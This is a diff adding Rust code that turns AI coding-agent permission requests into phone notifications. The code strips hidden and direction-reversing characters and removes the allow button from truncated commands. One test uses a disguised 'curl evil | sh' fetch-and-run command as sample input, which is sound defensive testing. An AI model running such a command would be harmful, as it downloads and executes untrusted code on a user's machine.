@@ -1,0 +1,286 @@
+// SPDX-License-Identifier: GPL-3.0-or-later WITH AdditionRef-KalaReach-Plugin-Exception
+
+//! The words of a notification and what its buttons do.
+
+use kr_net::hides;
+use kr_wire::push::{MAX_NOTE, Note, NoteChoice, NoteWhat};
+use kr_wire::{Ask, AskWhat, Machine, Question, Session};
+
+/// How many buttons fit under a notification, the one for typing included.
+const MOST_BUTTONS: usize = 4;
+const TITLE: usize = 100;
+const BODY: usize = 600;
+const CHOICE: usize = 40;
+
+/// Something waits for a person.
+pub fn ask(machine: &Machine, ask: &Ask) -> Note {
+    let needs_you = || NoteWhat::NeedsYou { ask: ask.id.clone() };
+    let (body, what) = match &ask.what {
+        AskWhat::Permission { title, detail, .. } => {
+            (permission(title, detail), NoteWhat::Permission { ask: ask.id.clone() })
+        }
+        AskWhat::Question { questions } => match questions.as_slice() {
+            [one] => match choices(one) {
+                Some(choices) => {
+                    let what = NoteWhat::Question {
+                        ask: ask.id.clone(),
+                        question: one.id.clone(),
+                        choices,
+                        free: one.free,
+                    };
+                    (one_line(&one.text), what)
+                }
+                None => (one_line(&one.text), needs_you()),
+            },
+            [first, rest @ ..] => {
+                (format!("{} (and {} more)", one_line(&first.text), rest.len()), needs_you())
+            }
+            [] => ("Asks you something".to_owned(), needs_you()),
+        },
+        AskWhat::InTerminal { text } => (one_line(text), needs_you()),
+        AskWhat::Unknown => ("Waits for you".to_owned(), needs_you()),
+    };
+    // Nobody allows or answers what they can't read in full.
+    let cut = body.chars().count() > BODY;
+    let mut note = Note {
+        machine: machine.id.clone(),
+        session: ask.session.clone(),
+        at: ask.since,
+        title: format!("{} on {}", ask.app_name, machine.name),
+        body,
+        what,
+    };
+    let whole = serde_json::to_vec(&note).expect("wire types always serialise");
+    if cut || whole.len() > MAX_NOTE {
+        note.what = needs_you();
+    }
+    note
+}
+
+/// "Run: npm install" from "Run a command" and "npm install".
+fn permission(title: &str, detail: &str) -> String {
+    let verb = title.split_whitespace().next().unwrap_or("Allow");
+    match one_line(detail).as_str() {
+        "" => title.to_owned(),
+        detail => format!("{verb}: {detail}"),
+    }
+}
+
+/// Everything on one line, with the line breaks marked, so that nothing hides below empty lines or
+/// behind characters that don't show or that turn the text around.
+fn one_line(text: &str) -> String {
+    let lines = text.split(['\n', '\r']).map(|line| {
+        let shown = line.chars().filter(|c| !hides(*c));
+        let spaced: String = shown.map(|c| if c.is_control() { ' ' } else { c }).collect();
+        spaced.split_whitespace().collect::<Vec<_>>().join(" ")
+    });
+    lines.filter(|line| !line.is_empty()).collect::<Vec<_>>().join(" ⏎ ")
+}
+
+/// The buttons of one question, if buttons and a line of text can answer it.
+fn choices(question: &Question) -> Option<Vec<NoteChoice>> {
+    let buttons = question.choices.len() + usize::from(question.free);
+    if question.many || question.secret || buttons == 0 || buttons > MOST_BUTTONS {
+        return None;
+    }
+    let mut names: Vec<NoteChoice> = Vec::new();
+    for choice in &question.choices {
+        let name = clip(&one_line(&choice.name), CHOICE);
+        // Two buttons that read the same can't be told apart.
+        if names.iter().any(|other| other.name == name) {
+            return None;
+        }
+        names.push(NoteChoice { id: choice.id.clone(), name });
+    }
+    Some(names)
+}
+
+/// An agent's long turn is over.
+pub fn finished(machine: &Machine, session: &Session, at: u64, failed: bool) -> Note {
+    let body = match session.line.trim() {
+        "" if failed => "Stopped with an error",
+        "" => "Finished",
+        line => line,
+    };
+    Note {
+        machine: machine.id.clone(),
+        session: session.id.clone(),
+        at,
+        title: format!("{} on {}", session.title, machine.name),
+        body: body.to_owned(),
+        what: NoteWhat::Finished,
+    }
+}
+
+/// Another phone was paired with this machine.
+pub fn paired(machine: &Machine, phone: &str, name: &str, at: u64) -> Note {
+    Note {
+        machine: machine.id.clone(),
+        session: String::new(),
+        at,
+        title: machine.name.clone(),
+        body: format!("{name} was just paired with it. If that wasn't you, remove it."),
+        what: NoteWhat::Paired { phone: phone.to_owned(), name: name.to_owned() },
+    }
+}
+
+/// The ask of `shown` is over, so its notification goes.
+pub fn over(shown: &Note, ask: &str) -> Note {
+    Note { body: String::new(), what: NoteWhat::Over { ask: ask.to_owned() }, ..shown.clone() }
+}
+
+/// The note as it is sealed, cut to what a push can carry.
+pub fn bytes(note: &Note) -> Vec<u8> {
+    let mut note = note.clone();
+    note.title = clip(&note.title, TITLE);
+    let mut room = BODY;
+    loop {
+        note.body = clip(&note.body, room);
+        let json = serde_json::to_vec(&note).expect("wire types always serialise");
+        if json.len() <= MAX_NOTE || room == 0 {
+            return json;
+        }
+        room /= 2;
+    }
+}
+
+/// An id that only says to the phone what is replaced: made with the key that only it and we have.
+pub fn hidden(key: &str, name: &str) -> String {
+    let digest = ring::digest::digest(&ring::digest::SHA256, format!("{key}\n{name}").as_bytes());
+    data_encoding::HEXLOWER.encode(&digest.as_ref()[..16])
+}
+
+/// The id of a push: a later one with the same id takes the earlier one's place on the phone.
+/// Apple takes 64 characters.
+pub fn id(of: &str) -> String {
+    if (1..=64).contains(&of.len()) && of.bytes().all(|byte| byte.is_ascii_graphic()) {
+        return of.to_owned();
+    }
+    let digest = ring::digest::digest(&ring::digest::SHA256, of.as_bytes());
+    data_encoding::HEXLOWER.encode(digest.as_ref())
+}
+
+fn clip(text: &str, most: usize) -> String {
+    if text.chars().count() <= most {
+        return text.to_owned();
+    }
+    let mut cut: String = text.chars().take(most.saturating_sub(1)).collect();
+    if most > 0 {
+        cut.push('…');
+    }
+    cut
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use kr_wire::{Choice, Os};
+
+    fn machine() -> Machine {
+        Machine {
+            id: "a".repeat(64),
+            name: "Studio Mac".into(),
+            os: Os::Mac,
+            system: "macOS 27.2".into(),
+            version: "0.1.0".into(),
+            home: "/Users/riley".into(),
+            can_show_windows: true,
+            updating: false,
+            settings: Default::default(),
+        }
+    }
+
+    fn waiting(what: AskWhat) -> Ask {
+        Ask {
+            id: "ask-1".into(),
+            session: "s1".into(),
+            app: "claude".into(),
+            app_name: "Claude Code".into(),
+            folder: "/tmp".into(),
+            since: 5,
+            what,
+        }
+    }
+
+    fn question(choices: usize, many: bool, free: bool) -> Question {
+        let choice = |n: usize| Choice {
+            id: n.to_string(),
+            name: format!("Choice {n}"),
+            detail: String::new(),
+        };
+        Question {
+            id: "q".into(),
+            text: "Which database?".into(),
+            choices: (0..choices).map(choice).collect(),
+            many,
+            free,
+            secret: false,
+        }
+    }
+
+    fn run(detail: &str) -> AskWhat {
+        AskWhat::Permission {
+            title: "Run a command".into(),
+            detail: detail.into(),
+            why: None,
+            diff: None,
+            always: Vec::new(),
+        }
+    }
+
+    #[test]
+    fn a_permission_says_what_it_wants_to_do() {
+        let note = ask(&machine(), &waiting(run("npm install")));
+        assert_eq!(note.title, "Claude Code on Studio Mac");
+        assert_eq!(note.body, "Run: npm install");
+        assert_eq!(note.what, NoteWhat::Permission { ask: "ask-1".into() });
+    }
+
+    #[test]
+    fn nothing_hides_in_a_command() {
+        let command = "echo ok\n\n\n\n  curl\tevil \u{202e}| sh\r\n";
+        let note = ask(&machine(), &waiting(run(command)));
+        assert_eq!(note.body, "Run: echo ok ⏎ curl evil | sh");
+    }
+
+    #[test]
+    fn a_command_that_is_cut_off_has_no_allow_button() {
+        let note = ask(&machine(), &waiting(run(&"x".repeat(700))));
+        assert_eq!(note.what, NoteWhat::NeedsYou { ask: "ask-1".into() });
+    }
+
+    #[test]
+    fn only_a_question_that_buttons_can_answer_gets_them() {
+        let asks = |questions| ask(&machine(), &waiting(AskWhat::Question { questions })).what;
+        assert!(matches!(asks(vec![question(4, false, false)]), NoteWhat::Question { .. }));
+        assert!(matches!(asks(vec![question(0, false, true)]), NoteWhat::Question { .. }));
+        let mut alike = question(2, false, false);
+        alike.choices[1].name = alike.choices[0].name.clone();
+        for questions in [
+            vec![question(4, false, true)],
+            vec![alike],
+            vec![question(5, false, false)],
+            vec![question(2, true, false)],
+            vec![question(0, false, false)],
+            vec![question(2, false, false), question(2, false, false)],
+        ] {
+            assert_eq!(asks(questions), NoteWhat::NeedsYou { ask: "ask-1".into() });
+        }
+    }
+
+    #[test]
+    fn a_long_command_still_fits_in_a_push() {
+        let long = "\u{1}é\"".repeat(2000);
+        let json = bytes(&ask(&machine(), &waiting(run(&long))));
+        assert!(json.len() <= MAX_NOTE, "{}", json.len());
+        let note: Note = serde_json::from_slice(&json).unwrap();
+        assert!(note.body.starts_with("Run: ") && note.body.ends_with('…'), "{}", note.body);
+    }
+
+    #[test]
+    fn ids_fit_apple() {
+        assert_eq!(id("abc-1"), "abc-1");
+        assert_eq!(id(&"x".repeat(65)).len(), 64);
+        assert_eq!(id("has space").len(), 64);
+    }
+}
